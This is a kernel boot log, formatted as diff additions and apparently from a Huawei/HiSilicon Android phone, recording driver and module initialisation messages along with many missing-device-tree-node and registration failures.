+[    0.000000s][pid:1,cpu1,swapper/0,2][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,3][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,4][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,5][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,6][blackbox]:<bbox fail>rdr_register_exception fail, ret = [0]
+[    0.000000s][pid:1,cpu1,swapper/0,7][blackbox]:[rdr_hisiap_register_exception], end
+[    0.000000s][pid:1,cpu1,swapper/0,8][blackbox]:>>>>>enter blackbox rdr_register_module_ops: 0198
+[    0.000000s][pid:1,cpu1,swapper/0,9][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,0][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,1][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,2][blackbox]:<<<<<exit  blackbox rdr_register_module_ops: 0206
+[    0.000000s][pid:1,cpu1,swapper/0,3][blackbox]:<bbox fail>rdr_register_module_ops fail, ret = [-1]
+[    0.000000s][pid:1,cpu1,swapper/0,4][blackbox]:<bbox fail>rdr_hisiap_init rdr_hisiap_register_core fail, ret = [-1]
+[    0.000000s][pid:1,cpu1,swapper/0,5]rdr_audio_adapter audio[I]:769: enter blackbox
+[    0.000000s][pid:1,cpu1,swapper/0,6]rdr_audio_adapter audio[I]:732: enter blackbox
+[    0.000000s][pid:1,cpu1,swapper/0,7][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,8][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,9][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,0]rdr_audio_adapter audio[E]:736: regist audio exception fail, index: 0
+[    0.000000s][pid:1,cpu1,swapper/0,1][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,2][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,3][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,4]rdr_audio_adapter audio[E]:736: regist audio exception fail, index: 1
+[    0.000000s][pid:1,cpu1,swapper/0,5][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,6][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,7][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,8]rdr_audio_adapter audio[E]:736: regist audio exception fail, index: 2
+[    0.000000s][pid:1,cpu1,swapper/0,9][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,0][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,1][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,2]rdr_audio_adapter audio[E]:736: regist audio exception fail, index: 3
+[    0.000000s][pid:1,cpu1,swapper/0,3]rdr_audio_adapter audio[I]:741: exit  blackbox
+[    0.000000s][pid:1,cpu1,swapper/0,4]rdr_audio_adapter audio[E]:752: rdr dsp register exception fail
+[    0.000000s][pid:1,cpu1,swapper/0,5]rdr_audio_adapter audio[E]:773: init early fail
+[    0.000000s][pid:1,cpu1,swapper/0,6]rdr_audio_adapter audio[I]:774: exit blackbox
+[    0.000000s][pid:1,cpu1,swapper/0,7]<bbox fail>hisi_bl31_panic_init: no compatible node found
+[    0.000000s][pid:1,cpu1,swapper/0,8]ddr_perf_ctrl_init: no compatible node found!
+[    0.000000s][pid:1,cpu1,swapper/0,9]hhee probe init
+[    0.000000s][pid:1,cpu1,swapper/0,0][isplog_init] +
+[    0.000000s][pid:1,cpu1,swapper/0,1][isplog_init] -
+[    0.000000s][pid:1,cpu1,swapper/0,2][blackbox]:>>>>>enter blackbox rdr_register_module_ops: 0198
+[    0.000000s][pid:1,cpu1,swapper/0,3][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,4][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,5][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,6][blackbox]:<<<<<exit  blackbox rdr_register_module_ops: 0206
+[    0.000000s][pid:1,cpu1,swapper/0,7]([tzdriver] 1, swapper/0)tee_rdr_register_core: register rdr mem failed
+[    0.000000s][pid:1,cpu1,swapper/0,8]([tzdriver] 1, swapper/0)register_mem_cfg: register log mem failed ffffffff
+[    0.000000s][pid:1,cpu1,swapper/0,9][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu1,swapper/0,0][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu1,swapper/0,1][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu1,swapper/0,2]([tzdriver] 1, swapper/0)register_log_exception: register exception info failed
+[    0.000000s][pid:1,cpu1,swapper/0,3]([tzdriver] 1, swapper/0)register_mem_cfg: teeos register exception to log module failed
+[    0.000000s][pid:1,cpu1,swapper/0,4][npu_module_init][2211]: platform device and driver register!
+[    0.000000s]
+[    0.000000s][pid:1,cpu1,swapper/0,5][pm_runtime_probe_core0][2014]: pm_runtime_probe_core0 ok
+[    0.000000s]
+[    0.000000s][pid:1,cpu1,swapper/0,6][pm_runtime_probe_core1][2047]: pm_runtime_probe_core1 ok
+[    0.000000s]
+[    0.000000s][pid:1,cpu4,swapper/0,7][I/hwlog_kernel] hw_log: created hwlog_wq
+[    0.000000s][pid:1,cpu4,swapper/0,8]bootfail: func: bootfail_init line: 253, Register panic notifier in bootfail!
+[    0.000000s][pid:1,cpu4,swapper/0,9]bootfail: BootDetector is disabled!
+[    0.000000s][pid:1,cpu4,swapper/0,0]bootfail: func: bootfail_init line: 260, int bootfail common failed!
+[    0.000000s][pid:1,cpu4,swapper/0,1]hitrace_init begin
+[    0.000000s][pid:1,cpu4,swapper/0,2]hitrace debug init
+[    0.000000s][pid:1,cpu4,swapper/0,3]hung_wp_screen_init: +
+[    0.000000s][pid:1,cpu2,swapper/0,4]hung_wp_screen_init: -
+[    0.000000s][pid:1,cpu2,swapper/0,5][I/ril_sim_netlink] sim_netlink_init: enter
+[    0.000000s][pid:1,cpu2,swapper/0,6][I/ril_sim_netlink] sim_netlink_init: netlink_kernel_create success
+[    0.000000s][pid:1,cpu4,swapper/0,7][I/ril_sim_netlink] sim_netlink_init: end
+[    0.000000s][pid:182,cpu2,sim_netlink_thr,8][I/ril_sim_netlink] sim_netlink_thread: enter
+[    0.000000s][pid:1,cpu4,swapper/0,9][HW_CONN] hw_connectivity_init enter
+[    0.000000s][pid:1,cpu4,swapper/0,0]Unable to find hw_connectivity, using default
+[    0.000000s][pid:1,cpu4,swapper/0,1][DRV_GPS, I k3_gps_bcm_init:652]gps chip type is matched with Broadcom, continue
+[    0.000000s][pid:1,cpu4,swapper/0,2][DRV_GPS, I k3_gps_bcm_init:658]gps chip type is matched with Broadcom, but is not 4775
+[    0.000000s][pid:1,cpu4,swapper/0,3]Unable to find hw_connectivity, using default
+[    0.000000s][pid:1,cpu4,swapper/0,4][DRV_GPS, I bcm_tty_init:768]bcm tty chip type is matched with Broadcom, continue
+[    0.000000s][pid:1,cpu4,swapper/0,5][DRV_GPS, E bcm_tty_init:787][SSPBBD]gpstty driver fail to find OF node huawei,gps_power
+[    0.000000s][pid:1,cpu4,swapper/0,6]Unable to find hw_connectivity, using default
+[    0.000000s][pid:1,cpu4,swapper/0,7]BT chip type is matched with Broadcom, continue
+[    0.000000s][pid:1,cpu4,swapper/0,8]Unable to find hw_connectivity, using default
+[    0.000000s][pid:1,cpu4,swapper/0,9]BT-sleep chip type is matched with Broadcom, continue
+[    0.000000s][pid:1,cpu4,swapper/0,0]Unable to find hw_connectivity, using default
+[    0.000000s][pid:1,cpu4,swapper/0,1][I/dev_wifi] wifi chip type is matched with Broadcom, continue
+[    0.000000s][pid:1,cpu4,swapper/0,2]hwad:nf_init success
+[    0.000000s][pid:1,cpu4,swapper/0,3][I/nb_netlink] nb_netlink_init: nb_netlink_init success
+[    0.000000s][pid:1,cpu2,swapper/0,4][I/nb_netlink] nb_netlink_module_init:nb_netlink module inited
+[    0.000000s][pid:1,cpu2,swapper/0,5]media acceleration initial success
+[    0.000000s][pid:1,cpu2,swapper/0,6]KSI init success
+[    0.000000s][pid:1,cpu2,swapper/0,7]himos_stats_report_init enter()
+[    0.000000s][pid:1,cpu2,swapper/0,8]himos_stats_report_init exit()
+[    0.000000s][pid:1,cpu2,swapper/0,9][I/wireless_tx] [wireless_tx_logic_ops_register] type = 0
+[    0.000000s][pid:1,cpu4,swapper/0,0]hw_kstate kstate_init: inited!
+[    0.000000s][pid:1,cpu4,swapper/0,1][I/DSM] client dsm_recovery register success
+[    0.000000s][pid:1,cpu4,swapper/0,2][I/ak8789] init
+[    0.000000s][pid:1,cpu4,swapper/0,3][I/fingerprint] fingerprint_init OK
+[    0.000000s][pid:1,cpu4,swapper/0,4][I/color_sensor] rohm_rohm bh1749: init
+[    0.000000s][pid:1,cpu4,swapper/0,5][I/color_sensor] rohm_bh1749: 0
+[    0.000000s][pid:1,cpu4,swapper/0,6][I/color_sensor] ams_tcs3430: init
+[    0.000000s][pid:1,cpu4,swapper/0,7][I/color_sensor] ams_tcs3430: 0
+[    0.000000s][pid:1,cpu4,swapper/0,8][I/color_sensor] tcs3707_init
+[    0.000000s][pid:1,cpu4,swapper/0,9][I/color_sensor] tcs3707_init 0
+[    0.000000s][pid:1,cpu4,swapper/0,0][I/color_sensor] rohm_bu27006_init
+[    0.000000s][pid:1,cpu4,swapper/0,1][E/color_sensor] bu27006 node NOT found
+[    0.000000s][pid:1,cpu4,swapper/0,2][I/color_sensor] as7341_init
+[    0.000000s][pid:1,cpu4,swapper/0,3][I/color_sensor] as7341_init 0
+[    0.000000s][pid:1,cpu4,swapper/0,4][I/huawei_pmic] init
+[    0.000000s][pid:1,cpu4,swapper/0,5][I/tp_color] tp_color_info_init: ++
+[    0.000000s][pid:1,cpu4,swapper/0,6][I/tp_color] tp_color_info_init: --
+[    0.000000s][pid:1,cpu4,swapper/0,7][I/antenna_boardid_detect] into init
+[    0.000000s][pid:1,cpu4,swapper/0,8][E/madapt] madapt_init, complete!
+[    0.000000s][pid:1,cpu4,swapper/0,9][I/dp_aux_switch] dp_aux_switch_init: enter
+[    0.000000s][pid:1,cpu4,swapper/0,0][I/dp_aux_switch] dp_aux_switch_init: success
+[    0.000000s][pid:1,cpu4,swapper/0,1][I/dp_source_switch] dp_source_mode_init: enter
+[    0.000000s][pid:1,cpu4,swapper/0,2][I/dp_source_switch] dp_source_mode_parse_dts: enter
+[    0.000000s][pid:1,cpu4,swapper/0,3][I/dp_source_switch] dp_source_mode_parse_dts: not found dts node
+[    0.000000s][pid:1,cpu4,swapper/0,4][I/dp_source_switch] dp_source_mode_create_file: create success
+[    0.000000s][pid:1,cpu4,swapper/0,5][I/dp_source_switch] dp_source_mode_init: init success
+[    0.000000s][pid:1,cpu4,swapper/0,6][I/dp_dsm] dp_dsm_init: enter
+[    0.000000s][pid:1,cpu4,swapper/0,7][I/DSM] client dsm_dp register success
+[    0.000000s][pid:1,cpu4,swapper/0,8][I/dp_dsm] dp_dsm_init: init success
+[    0.000000s][pid:1,cpu4,swapper/0,9][blackbox]:<bbox fail>[rdr_common_early_init], find rdr_memory node fail!
+[    0.000000s][pid:1,cpu4,swapper/0,0][blackbox]:<bbox fail>rdr_common_early_init faild
+[    0.000000s][pid:1,cpu4,swapper/0,1][blackbox]:<bbox fail>rdr init faild!
+[    0.000000s][pid:1,cpu4,swapper/0,2]vendor_exception_init: rdr_register_exception expect 2148532224 but 0
+[    0.000000s][pid:1,cpu4,swapper/0,3] hwdps: Installing hwdps
+[    0.000000s]
+[    0.000000s][pid:1,cpu7,swapper/0,4] hwdps: hwdps installed
+[    0.000000s]
+[    0.000000s][pid:1,cpu7,swapper/0,5][I/card_tray_detect] into init
+[    0.000000s][pid:1,cpu7,swapper/0,6][I/comb_key] init
+[    0.000000s][pid:1,cpu7,swapper/0,7][I/comb_key] comb_key_info_register success
+[    0.000000s][pid:1,cpu7,swapper/0,8]wakeup_init: wakeup driver register succeed
+[    0.000000s][pid:1,cpu7,swapper/0,9][I/mcskytone] mcskytone_init, complete!
+[    0.000000s][pid:1,cpu7,swapper/0,0] HWSDP: Installing hwsdp ...
+[    0.000000s][pid:1,cpu2,swapper/0,1] HWSDP: hwsdp installed...
+[    0.000000s][pid:1,cpu2,swapper/0,2][I/power_test] dc_mmi registered, t_ops=1
+[    0.000000s][pid:1,cpu2,swapper/0,3][I/power_test] wl_hw_test registered, t_ops=2
+[    0.000000s][pid:1,cpu2,swapper/0,4][I/power_test] wlc_mmi registered, t_ops=3
+[    0.000000s][pid:1,cpu2,swapper/0,5][I/wireless_tst_coil] [module_init] succ
+[    0.000000s][pid:1,cpu2,swapper/0,6][E/power_dts] compatible huawei,wireless_charger get fail
+[    0.000000s][pid:1,cpu2,swapper/0,7]Unable to find hw_connectivity, using default
+[    0.000000s][pid:1,cpu2,swapper/0,8]plat_1105:E]is_my_chip_hi1105]cfg dev board chip type is not match hisi, skip driver init
+[    0.000000s][pid:1,cpu2,swapper/0,9]Unable to find hw_connectivity, using default
+[    0.000000s][pid:1,cpu2,swapper/0,0]plat_1105:E]is_my_chip_hi1105]cfg dev board chip type is not match hisi, skip driver init
+[    0.000000s][pid:1,cpu2,swapper/0,1]Unable to find hw_connectivity, using default
+[    0.000000s][pid:1,cpu2,swapper/0,2]plat_1105:E]is_my_chip_hi1105]cfg dev board chip type is not match hisi, skip driver init
+[    0.000000s][pid:1,cpu2,swapper/0,3]Unable to find hw_connectivity, using default
+[    0.000000s][pid:1,cpu2,swapper/0,4]plat_1105:E]is_my_chip_hi1105]cfg dev board chip type is not match hisi, skip driver init
+[    0.000000s][pid:1,cpu2,swapper/0,5]Unable to find hw_connectivity, using default
+[    0.000000s][pid:1,cpu2,swapper/0,6]plat_1105:E]is_my_chip_hi1105]cfg dev board chip type is not match hisi, skip driver init
+[    0.000000s][pid:1,cpu2,swapper/0,7]Unable to find hw_connectivity, using default
+[    0.000000s][pid:1,cpu2,swapper/0,8]plat_1105:E]is_my_chip_hi1105]cfg dev board chip type is not match hisi, skip driver init
+[    0.000000s][pid:1,cpu2,swapper/0,9]Unable to find hw_connectivity, using default
+[    0.000000s][pid:1,cpu2,swapper/0,0]plat_1105:E]is_my_chip_hi1105]cfg dev board chip type is not match hisi, skip driver init
+[    0.000000s][pid:1,cpu2,swapper/0,1]Unable to find hw_connectivity, using default
+[    0.000000s][pid:1,cpu2,swapper/0,2]plat_1102a:E]is_my_chip_etc2]cfg dev board chip type is not match, skip driver init
+[    0.000000s][pid:1,cpu2,swapper/0,3]Unable to find hw_connectivity, using default
+[    0.000000s][pid:1,cpu2,swapper/0,4]plat_1102a:E]is_my_chip_etc2]cfg dev board chip type is not match, skip driver init
+[    0.000000s][pid:1,cpu2,swapper/0,5]crbroi_mem: crbroi_mem_func_init: get crbroi_mem <0xffffffff, 0xffffffff, 0xffffffff, 0xffffffff>
+[    0.000000s][pid:1,cpu2,swapper/0,6]cpuload: pidstat init ok!
+[    0.000000s][pid:1,cpu2,swapper/0,7][I/emcom_netlink] emcom_netlink_init emcom_netlink_init: emcom_netlink_init success
+[    0.000000s][pid:1,cpu4,swapper/0,8][I/emcom_mpflow] emcom_xengine_mpflow_init mpflow init
+[    0.000000s][pid:1,cpu4,swapper/0,9][I/ARGO] smfi_init : FI init kernel module successfully
+[    0.000000s][pid:1,cpu2,swapper/0,0][I/EMCOM_FI_KERNEL] fi_init init success
+[    0.000000s][pid:1,cpu2,swapper/0,1]usbcore: registered new interface driver snd-usb-audio
+[    0.000000s][pid:1,cpu2,swapper/0,2]da_separate_machine audio[I]:262: soc init
+[    0.000000s][pid:1,cpu2,swapper/0,3]GACT probability NOT on
+[    0.000000s][pid:1,cpu2,swapper/0,4]Mirror/redirect action on
+[    0.000000s][pid:1,cpu2,swapper/0,5]u32 classifier
+[    0.000000s][pid:1,cpu2,swapper/0,6]    Actions configured
+[    0.000000s][pid:1,cpu2,swapper/0,7]Netfilter messages via NETLINK v0.30.
+[    0.000000s][pid:1,cpu2,swapper/0,8]nfnl_acct: registering with nfnetlink.
+[    0.000000s][pid:1,cpu2,swapper/0,9]nf_conntrack version 0.5.0 (16384 buckets, 65536 max)
+[    0.000000s][pid:1,cpu2,swapper/0,0]ctnetlink v0.93: registering with nfnetlink.
+[    0.000000s][pid:1,cpu2,swapper/0,1]nf_tables: (c) 2007-2009 Patrick McHardy <kaber@trash.net>
+[    0.000000s][pid:1,cpu2,swapper/0,2]xt_time: kernel timezone is -0000
+[    0.000000s][pid:1,cpu2,swapper/0,3]gre: GRE over IPv4 demultiplexor driver
+[    0.000000s][pid:1,cpu2,swapper/0,4]IPv4 over IPsec tunneling driver
+[    0.000000s][pid:1,cpu2,swapper/0,5]wifi_audio<INFO>[netdev_notifier_event:74]: netdev notifier event 16
+[    0.000000s][pid:1,cpu2,swapper/0,6]wifi_audio<INFO>[netdev_notifier_event:74]: netdev notifier event 5
+[    0.000000s][pid:1,cpu2,swapper/0,7]ip_tables: (C) 2000-2006 Netfilter Core Team
+[    0.000000s][pid:1,cpu2,swapper/0,8]arp_tables: arp_tables: (C) 2002 David S. Miller
+[    0.000000s][pid:1,cpu2,swapper/0,9]Initializing XFRM netlink socket
+[    0.000000s][pid:1,cpu2,swapper/0,0]IPsec XFRM device driver
+[    0.000000s][pid:1,cpu2,swapper/0,1]NET: Registered protocol family 10
+[    0.000000s][pid:1,cpu5,swapper/0,2]Segment Routing with IPv6
+[    0.000000s][pid:1,cpu5,swapper/0,3]mip6: Mobile IPv6
+[    0.000000s][pid:1,cpu5,swapper/0,4]ip6_tables: (C) 2000-2006 Netfilter Core Team
+[    0.000000s][pid:1,cpu6,swapper/0,5]wifi_audio<INFO>[netdev_notifier_event:74]: netdev notifier event 16
+[    0.000000s][pid:1,cpu6,swapper/0,6]wifi_audio<INFO>[netdev_notifier_event:74]: netdev notifier event 5
+[    0.000000s][pid:1,cpu6,swapper/0,7]sit: IPv6, IPv4 and MPLS over IPv4 tunneling driver
+[    0.000000s][pid:1,cpu6,swapper/0,8]wifi_audio<INFO>[netdev_notifier_event:74]: netdev notifier event 16
+[    0.000000s][pid:1,cpu6,swapper/0,9]wifi_audio<INFO>[netdev_notifier_event:74]: netdev notifier event 5
+[    0.000000s][pid:1,cpu6,swapper/0,0]wifi_audio<INFO>[netdev_notifier_event:74]: netdev notifier event 16
+[    0.000000s][pid:1,cpu6,swapper/0,1]wifi_audio<INFO>[netdev_notifier_event:74]: netdev notifier event 5
+[    0.000000s][pid:1,cpu6,swapper/0,2]NET: Registered protocol family 17
+[    0.000000s][pid:1,cpu6,swapper/0,3]NET: Registered protocol family 15
+[    0.000000s][pid:1,cpu2,swapper/0,4]l2tp_core: L2TP core driver, V2.0
+[    0.000000s][pid:1,cpu2,swapper/0,5]l2tp_ppp: PPPoL2TP kernel driver, V2.0
+[    0.000000s][pid:1,cpu2,swapper/0,6]Key type dns_resolver registered
+[    0.000000s][pid:1,cpu2,swapper/0,7][dfx_bootup_keypoint]:<bbox fail>value[93] is invalid
+[    0.000000s][pid:1,cpu2,swapper/0,8][I/wireless_charger] wireless_charger init ok
+[    0.000000s][pid:1,cpu2,swapper/0,9][I/wireless_tx] wireless_tx init ok
+[    0.000000s][pid:1,cpu2,swapper/0,0][I/power_if] total_ops=1 type=12:power_gpio ops register ok
+[    0.000000s][pid:1,cpu2,swapper/0,1]core_ctl: Creating CPU group 0
+[    0.000000s][pid:1,cpu6,swapper/0,2]registered taskstats version 1
+[    0.000000s][pid:1,cpu5,swapper/0,3]Key type encrypted registered
+[    0.000000s][pid:1,cpu5,swapper/0,4][lp8557]lp8557_module_init: in!
+[    0.000000s][pid:1,cpu5,swapper/0,5][lp8557]lp8557_module_init: ok!
+[    0.000000s][pid:1,cpu5,swapper/0,6][lp8556]lp8556_module_init: in!
+[    0.000000s][pid:1,cpu5,swapper/0,7][lp8556]lp8556_module_init: ok!
+[    0.000000s][pid:1,cpu5,swapper/0,8][lm36274]lm36274_module_init: in!
+[    0.000000s][pid:1,cpu5,swapper/0,9][lm36274]lm36274_module_init: ok!
+[    0.000000s][pid:1,cpu5,swapper/0,0][ktz8864]ktz8864_module_init: in!
+[    0.000000s][pid:1,cpu5,swapper/0,1][ktz8864]ktz8864_module_init: ok!
+[    0.000000s][pid:1,cpu5,swapper/0,2][rt4831]rt4831_module_init: in
+[    0.000000s][pid:1,cpu5,swapper/0,3][rt4831]rt4831_module_init: ok!
+[    0.000000s][pid:1,cpu5,swapper/0,4][nt50356]nt50356_module_init: in!
+[    0.000000s][pid:1,cpu5,swapper/0,5][nt50356]nt50356_module_init: ok!
+[    0.000000s][pid:1,cpu5,swapper/0,6]get_bias_ic_name: not found device node huawei,lcd_panel_type!
+[    0.000000s][pid:191,cpu5,kworker/5:1,7][Trace][kernel_stp_scanner][kernel_stp_scanner_register] kernel stp scanner list add node success
+[    0.000000s][pid:191,cpu5,kworker/5:1,8][TRACE][hw_rscan_module][rscan_init_do_work] +++root scan init end, result:0
+[    0.000000s][pid:1,cpu2,swapper/0,9][pmic_mntn]:[pmic_special_ocp_register]error, power name ldo16
+[    0.000000s][pid:1,cpu2,swapper/0,0][pmic_mntn]:[pmic_mntn_register_special_ocp]supply_sd register error
+[    0.000000s][pid:1,cpu2,swapper/0,1][I/DSM] client dsm_apcp register success
+[    0.000000s][pid:1,cpu2,swapper/0,2][I/DSM] client dsm_spi register success
+[    0.000000s][pid:1,cpu2,swapper/0,3][I/DSM] client smartpa register success
+[    0.000000s][pid:1,cpu2,swapper/0,4][I/DSM] client dsm_selinux register success
+[    0.000000s][pid:1,cpu2,swapper/0,5][I/DSM] client sdcard_vold register success
+[    0.000000s][pid:1,cpu2,swapper/0,6][I/DSM] client fbe_vold register success
+[    0.000000s][pid:1,cpu2,swapper/0,7][I/DSM] client dsm_e4defrag register success
+[    0.000000s][pid:1,cpu2,swapper/0,8][I/DSM] client dsm_uart register success
+[    0.000000s][pid:1,cpu2,swapper/0,9][I/DSM] client dsm_f2fsck register success
+[    0.000000s][pid:1,cpu2,swapper/0,0]ufshcd :uie_open_session: start ++
+[    0.000000s][pid:1,cpu2,swapper/0,1]([tzdriver] 1, swapper/0)teek_initialize_context: open device failed
+[    0.000000s][pid:1,cpu2,swapper/0,2]ufshcd :init_tee_context: InitializeContext failed, Ret=0xffff0000
+[    0.000000s][pid:1,cpu2,swapper/0,3]ufshcd :uie_open_session: failed end ++
+[    0.000000s][pid:1,cpu2,swapper/0,4]ufshcd :ufs: uie_open_session failed -65536, inline crypto disabled
+[    0.000000s][pid:1,cpu2,swapper/0,5]hctosys: unable to open rtc device (rtc0)
+[    0.000000s][pid:1,cpu2,swapper/0,6]powerhal_cfg_init cannot find powerhal dts.
+[    0.000000s][pid:1,cpu2,swapper/0,7]thermal_init: powerhal_init error
+[    0.000000s][pid:1,cpu2,swapper/0,8][I/TS_KIT] gtx8_ts_module_init: called
+[    0.000000s][pid:1,cpu2,swapper/0,9][E/TS_KIT] gtx8_ts_module_init:find_compatible_node error
+[    0.000000s][pid:1,cpu2,swapper/0,0][I/TS_KIT] gtx8_ts_module_init:fail
+[    0.000000s][pid:1,cpu2,swapper/0,1][I/TS_KIT]  sec_ts_module_init called here
+[    0.000000s][pid:1,cpu2,swapper/0,2][E/TS_KIT] huawei_ts, find_compatible_node huawei,ts_kit error
+[    0.000000s][pid:1,cpu2,swapper/0,3][I/TS_KIT] ts_module_init called here
+[    0.000000s][pid:1,cpu2,swapper/0,4][E/TS_KIT] huawei_ts, find_compatible_node huawei,ts_kit error
+[    0.000000s][pid:1,cpu2,swapper/0,5][E/TS_KIT]  st_ts_module_init: called
+[    0.000000s][pid:1,cpu2,swapper/0,6][E/TS_KIT] huawei_ts, find_compatible_node huawei,ts_kit error
+[    0.000000s][pid:1,cpu2,swapper/0,7][I/TS_KIT]  parade_module_init called here
+[    0.000000s][pid:1,cpu2,swapper/0,8][E/TS_KIT] huawei_ts, find_compatible_node huawei,ts_kit error
+[    0.000000s][pid:1,cpu2,swapper/0,9][I/TS_KIT]  atmel_module_init called here
+[    0.000000s][pid:1,cpu2,swapper/0,0][E/TS_KIT] huawei_ts, find_compatible_node huawei,ts_kit error
+[    0.000000s][pid:1,cpu2,swapper/0,1][I/TS_KIT] [elan]:elan_ktf_ts_init enter!
+[    0.000000s][pid:1,cpu2,swapper/0,2][E/TS_KIT] [elan]:huawei_ts, find_compatible_node huawei,ts_kit error
+[    0.000000s][pid:1,cpu2,swapper/0,3][dfx_bootup_keypoint]:<bbox fail>value[95] is invalid
+[    0.000000s][pid:1,cpu6,swapper/0,4]rpmb_operation_get: ops index:0 is not exist
+[    0.000000s][pid:1,cpu6,swapper/0,5]rpmb_init: cannot get rpmb ops
+[    0.000000s][pid:1,cpu6,swapper/0,6][I/smartpakit] smartpakit_init: platform_driver_register
+[    0.000000s][pid:1,cpu6,swapper/0,7]----hisi_inputhub_init--->
+[    0.000000s][pid:1,cpu6,swapper/0,8][E/sensorhub] judge_system_cache, no swing dev in DTS
+[    0.000000s][pid:1,cpu6,swapper/0,9][I/sensorhub] igs_hardware_bypass = 255 sc_flag = 4294967295 
+[    0.000000s][pid:1,cpu6,swapper/0,0][get_swing_dev_dts_status] : no swing dev..
+[    0.000000s][pid:1,cpu6,swapper/0,1]No fastboot TP_COLOR info
+[    0.000000s][pid:1,cpu6,swapper/0,2][E/sensorhub] light sensor LCD/TP ID error!
+[    0.000000s][pid:1,cpu6,swapper/0,3][E/sensorhub] light sensor read tp color is -22, 0xe1
+[    0.000000s][pid:1,cpu6,swapper/0,4]No fastboot reboot_reason info
+[    0.000000s][pid:1,cpu6,swapper/0,5][I/sensorhub] [sensorhub_io_driver_init] ++
+[    0.000000s][pid:1,cpu6,swapper/0,6][I/sensorhub] [sensorhub_io_driver_init] --
+[    0.000000s][pid:1,cpu6,swapper/0,7][E/sensorhub] is_sensorhub_disabled, can not find node  sensorhub_status n
+[    0.000000s][pid:1,cpu6,swapper/0,8][E/sensorhub] is_sensorhub_disabled, can not find node  sensorhub_status n
+[    0.000000s][pid:1,cpu6,swapper/0,9][E/irda] not find node irda,config
+[    0.000000s][pid:1,cpu6,swapper/0,0][E/irda] undefined chip type:1
+[    0.000000s][pid:1,cpu6,swapper/0,1][E/irda] not find node irda,config
+[    0.000000s][pid:1,cpu6,swapper/0,2][E/irda] unsupport irda detected function
+[    0.000000s][pid:1,cpu6,swapper/0,3]hw_kpg kpg_init: kstate_register_hook success
+[    0.000000s][pid:1,cpu2,swapper/0,4][I/weld_dect] weld_init = 0
+[    0.000000s][pid:1,cpu2,swapper/0,5][I/TS] ts_module_init:called here
+[    0.000000s][pid:1,cpu2,swapper/0,6][E/TS] can't find ts module node
+[    0.000000s][pid:1,cpu2,swapper/0,7][E/TS] get bus info failed:-22
+[    0.000000s][pid:1,cpu2,swapper/0,8]rt1711h_init (1.1.5_Huawei): initializing...
+[    0.000000s][pid:1,cpu2,swapper/0,9]rt1711h node not found...
+[    0.000000s][pid:1,cpu2,swapper/0,0][[IO_TRACE] io_trace_init:3251]Enter io_trace_init
+[    0.000000s][pid:1,cpu2,swapper/0,1][[IO_TRACE] io_trace_init:3261]io_trace_this is init!
+[    0.000000s][pid:1,cpu2,swapper/0,2][[IO_TRACE] io_trace_init:3266]total mem : 262200
+[    0.000000s][pid:1,cpu2,swapper/0,3][[IO_TRACE] io_trace_init:3267]Enter io_trace_init:3267
+[    0.000000s][pid:1,cpu6,swapper/0,4][[IO_TRACE] io_trace_init:3281]io count upload thread start succeed
+[    0.000000s][pid:1,cpu6,swapper/0,5][[IO_TRACE] io_trace_init:3289]manfid : 0x0
+[    0.000000s][pid:1,cpu6,swapper/0,6][I/power_sysfs] group hw_power/power_mesg create succ
+[    0.000000s][pid:1,cpu6,swapper/0,7][I/power_genl] get_total_ops: total=3
+[    0.000000s][pid:1,cpu6,swapper/0,8][I/power_genl] easy_ops: name=WLTX_AUTH [0]cmd=52
+[    0.000000s][pid:1,cpu6,swapper/0,9][I/power_genl] easy_ops: name=WLRX_AUTH [0]cmd=51
+[    0.000000s][pid:1,cpu6,swapper/0,0][I/power_genl] easy_ops: name=DC_AUTH [0]cmd=50
+[    0.000000s][pid:1,cpu2,swapper/0,1]reclaimacct: run reclaimacct_init successfully
+[    0.000000s][pid:1,cpu2,swapper/0,2]da_combine audio[I]:429: init
+[    0.000000s][pid:1,cpu2,swapper/0,3]da_combine audio[I]:421: init
+[    0.000000s][pid:1,cpu2,swapper/0,4]audio_dp_machine audio[I]:115: dp init
+[    0.000000s][pid:1,cpu2,swapper/0,5][hisi_aod]aod_driver_init: aod_driver_init
+[    0.000000s][pid:1,cpu2,swapper/0,6][pmu_dcxo_cp_cali_init]use_default: c1 reg 0x2e0, c2 reg 0x2df, c2 mask 0xf
